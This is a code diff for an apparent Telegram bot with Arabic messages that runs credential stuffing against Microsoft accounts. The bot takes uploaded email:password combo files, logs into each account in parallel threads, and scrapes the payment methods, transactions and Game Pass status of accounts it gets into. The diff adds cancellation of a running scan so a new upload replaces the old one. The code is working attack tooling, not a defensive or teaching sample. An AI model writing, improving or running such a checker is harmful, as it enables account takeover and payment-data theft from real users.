@@ -34,7 +34,8 @@ os.makedirs(TEMP_DIR, exist_ok=True)
 
 bot = telebot.TeleBot(BOT_TOKEN, parse_mode="HTML", threaded=True)
 
-ACTIVE_SCANS = set()
+# تخزين الفحص النشط لكل chat_id: {"cancel_event": Event, "thread": Thread}
+ACTIVE_SCANS = {}
 ACTIVE_SCANS_LOCK = threading.Lock()
 
 USER_AGENT = (
@@ -216,7 +217,10 @@ def parse_all_captures(pay_source: str, trans_source: str):
         return "Parsed with errors", "None"
 
 
-def check_single_account(username: str, password: str):
+def check_single_account(username: str, password: str, cancel_event: threading.Event):
+    if cancel_event.is_set():
+        return ("CANCELLED", None)
+
     session = requests.Session()
     session.headers.update({
         "User-Agent": USER_AGENT,
@@ -252,6 +256,9 @@ def check_single_account(username: str, password: str):
     }
 
     try:
+        if cancel_event.is_set():
+            return ("CANCELLED", None)
+
         resp = session.post(
             post_url,
             data=payload,
@@ -260,6 +267,10 @@ def check_single_account(username: str, password: str):
             timeout=TIMEOUT,
             verify=False,
         )
+
+        if cancel_event.is_set():
+            return ("CANCELLED", None)
+
         source = resp.text
         address = resp.url
         cookies_str = str(session.cookies.get_dict())
@@ -295,6 +306,9 @@ def check_single_account(username: str, password: str):
         )
 
         auth_resp = session.get(auth_get_url, allow_redirects=True, timeout=TIMEOUT, verify=False)
+        if cancel_event.is_set():
+            return ("CANCELLED", None)
+
         final_address = auth_resp.url
 
         atk = None
@@ -322,13 +336,20 @@ def check_single_account(username: str, password: str):
         trans_url = "https://paymentinstruments.mp.microsoft.com/v6.0/users/me/paymentTransactions"
 
         pay_resp = session.get(pay_url, headers=pay_headers, timeout=TIMEOUT, verify=False)
+        if cancel_event.is_set():
+            return ("CANCELLED", None)
+
         trans_resp = session.get(trans_url, headers=pay_headers, timeout=TIMEOUT, verify=False)
+        if cancel_event.is_set():
+            return ("CANCELLED", None)
 
         capture_data, sub_title = parse_all_captures(pay_resp.text, trans_resp.text)
         is_gp = has_gamepass_subscription(sub_title, capture_data)
         return ("HIT", {"capture": capture_data, "gamepass": is_gp})
 
     except Exception as e:
+        if cancel_event.is_set():
+            return ("CANCELLED", None)
         log_msg("CHECK_EXC", username, str(e))
         return ("ERROR", None)
     finally:
@@ -363,7 +384,7 @@ def delete_message_safe(chat_id: int, message_id) -> None:
         pass
 
 
-def run_scan_job(chat_id: int, combos, reply_to_msg_id=None):
+def run_scan_job(chat_id: int, combos, cancel_event: threading.Event, reply_to_msg_id=None):
     total = len(combos)
     lock = threading.Lock()
     stats = {"hits": 0, "bad": 0, "two_fa": 0, "errors": 0, "checked": 0}
@@ -376,7 +397,7 @@ def run_scan_job(chat_id: int, combos, reply_to_msg_id=None):
 
     def send_initial_notices():
         try:
-            if reply_to_msg_id is not None:
+            if not cancel_event.is_set() and reply_to_msg_id is not None:
                 s_msg = bot.send_message(
                     chat_id,
                     f"🚀 تم استلام <b>{total}</b> كومبو، جاري الفحص...",
@@ -386,7 +407,7 @@ def run_scan_job(chat_id: int, combos, reply_to_msg_id=None):
         except Exception:
             pass
 
-        if total > 15 and not done_event.is_set():
+        if total > 15 and not done_event.is_set() and not cancel_event.is_set():
             try:
                 p_msg = bot.send_message(
                     chat_id,
@@ -401,6 +422,8 @@ def run_scan_job(chat_id: int, combos, reply_to_msg_id=None):
 
     def progress_updater():
         while not done_event.wait(8):
+            if cancel_event.is_set():
+                break
             p_id = status_holder["progress_msg_id"]
             if p_id is None:
                 continue
@@ -424,8 +447,12 @@ def run_scan_job(chat_id: int, combos, reply_to_msg_id=None):
         updater_thread.start()
 
     def worker(combo):
+        if cancel_event.is_set():
+            return
         username, password = combo
-        status, info = check_single_account(username, password)
+        status, info = check_single_account(username, password, cancel_event)
+        if cancel_event.is_set() or status == "CANCELLED":
+            return
 
         if status == "HIT":
             info = info or {}
@@ -434,6 +461,8 @@ def run_scan_job(chat_id: int, combos, reply_to_msg_id=None):
             hit_key = f"{username}:{password}"
 
             with lock:
+                if cancel_event.is_set():
+                    return
                 stats["checked"] += 1
                 if hit_key in seen_hits:
                     return
@@ -445,6 +474,8 @@ def run_scan_job(chat_id: int, combos, reply_to_msg_id=None):
                     games_only_lines.append(f"{username}:{password} | {capture_data} | العاب فقط")
         else:
             with lock:
+                if cancel_event.is_set():
+                    return
                 stats["checked"] += 1
                 if status == "2FA":
                     stats["two_fa"] += 1
@@ -453,20 +484,40 @@ def run_scan_job(chat_id: int, combos, reply_to_msg_id=None):
                 else:
                     stats["bad"] += 1
 
+    executor = ThreadPoolExecutor(max_workers=THREADS)
     try:
-        with ThreadPoolExecutor(max_workers=THREADS) as ex:
-            futures = [ex.submit(worker, c) for c in combos]
-            for _ in as_completed(futures):
+        futures = [executor.submit(worker, c) for c in combos]
+        for fut in as_completed(futures):
+            if cancel_event.is_set():
+                for pending in futures:
+                    pending.cancel()
+                break
+            try:
+                fut.result()
+            except Exception:
                 pass
     finally:
         done_event.set()
-        notice_thread.join(timeout=2)
+        cancel_event.set()
+        try:
+            executor.shutdown(wait=False, cancel_futures=True)
+        except TypeError:
+            executor.shutdown(wait=False)
+
+        notice_thread.join(timeout=1.5)
         if updater_thread is not None:
-            updater_thread.join(timeout=2)
+            updater_thread.join(timeout=1.5)
+
         delete_message_safe(chat_id, status_holder["progress_msg_id"])
         delete_message_safe(chat_id, status_holder["status_msg_id"])
+
         with ACTIVE_SCANS_LOCK:
-            ACTIVE_SCANS.discard(chat_id)
+            current = ACTIVE_SCANS.get(chat_id)
+            if current and current.get("cancel_event") is cancel_event:
+                ACTIVE_SCANS.pop(chat_id, None)
+
+    if cancel_event.is_set():
+        return
 
     no_hits_line = "\n🚫 تم فحص الملف، لا يوجد صيد" if stats["hits"] == 0 else ""
 
@@ -514,11 +565,6 @@ def handle_document(message):
     if not is_authorized(message.chat.id):
         return
 
-    with ACTIVE_SCANS_LOCK:
-        if message.chat.id in ACTIVE_SCANS:
-            bot.reply_to(message, "⏳ يوجد فحص قيد التنفيذ حالياً، انتظر حتى ينتهي.")
-            return
-
     doc = message.document
     if not doc.file_name or not doc.file_name.lower().endswith(".txt"):
         bot.reply_to(message, "⚠️ يرجى إرسال ملف نصي بصيغة <code>.txt</code> فقط.")
@@ -538,21 +584,36 @@ def handle_document(message):
             bot.reply_to(message, "❌ لم أجد أسطر كومبو صالحة بصيغة <code>email:password</code> داخل الملف.")
             return
 
+        old_entry = None
         with ACTIVE_SCANS_LOCK:
-            if message.chat.id in ACTIVE_SCANS:
-                bot.reply_to(message, "⏳ يوجد فحص قيد التنفيذ حالياً، انتظر حتى ينتهي.")
-                return
-            ACTIVE_SCANS.add(message.chat.id)
+            old_entry = ACTIVE_SCANS.get(message.chat.id)
+            if old_entry and old_entry.get("cancel_event"):
+                old_entry["cancel_event"].set()
+
+        if old_entry and old_entry.get("thread"):
+            old_entry["thread"].join(timeout=1.5)
+
+        new_cancel_event = threading.Event()
+        scan_thread = threading.Thread(
+            target=run_scan_job,
+            args=(message.chat.id, combos, new_cancel_event, getattr(message, "message_id", None)),
+            daemon=True,
+        )
+
+        with ACTIVE_SCANS_LOCK:
+            ACTIVE_SCANS[message.chat.id] = {
+                "cancel_event": new_cancel_event,
+                "thread": scan_thread,
+            }
 
         try:
-            threading.Thread(
-                target=run_scan_job,
-                args=(message.chat.id, combos, getattr(message, "message_id", None)),
-                daemon=True,
-            ).start()
+            scan_thread.start()
         except Exception:
+            new_cancel_event.set()
             with ACTIVE_SCANS_LOCK:
-                ACTIVE_SCANS.discard(message.chat.id)
+                current = ACTIVE_SCANS.get(message.chat.id)
+                if current and current.get("cancel_event") is new_cancel_event:
+                    ACTIVE_SCANS.pop(message.chat.id, None)
             raise
     except Exception as e:
         bot.reply_to(message, f"❌ حدث خطأ أثناء استلام الملف: <code>{e}</code>")
